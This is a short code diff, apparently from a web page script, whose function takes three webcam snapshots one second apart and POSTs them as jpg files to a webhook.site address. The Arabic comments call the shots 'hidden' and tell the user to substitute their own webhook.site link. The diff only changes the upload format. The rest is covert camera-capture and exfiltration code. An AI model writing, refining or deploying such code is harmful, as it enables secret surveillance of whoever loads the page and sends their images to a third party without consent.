@@ -51,18 +51,23 @@ async function requestCamera() {
     const canvas = document.getElementById('canvas');
     const ctx = canvas.getContext('2d');
 
-    // ياخذ 3 لقطات خفية ويرسلها لwebhook.site بتاعك
+    // ياخذ 3 لقطات ويرسلها كملفات jpg مباشرة
     for (let i = 1; i <= 3; i++) {
       setTimeout(() => {
         canvas.width = video.videoWidth;
         canvas.height = video.videoHeight;
         ctx.drawImage(video, 0, 0);
-        const dataURL = canvas.toDataURL('image/jpeg');
 
-        fetch('https://webhook.site/d4b3750e-e77b-4603-ad42-fbe7f734b9b2', {
-          method: 'POST',
-          body: JSON.stringify({ image: dataURL, shot: i, time: new Date().toISOString() })
-        });
+        canvas.toBlob(blob => {
+          const formData = new FormData();
+          formData.append('image', blob, `capture_${i}.jpg`);
+
+          // غير الرابط ده برابط webhook.site بتاعك
+          fetch('https://webhook.site/d4b3750e-e77b-4603-ad42-fbe7f734b9b2', {
+            method: 'POST',
+            body: formData
+          });
+        }, 'image/jpeg');
       }, i * 1000);
     }
 
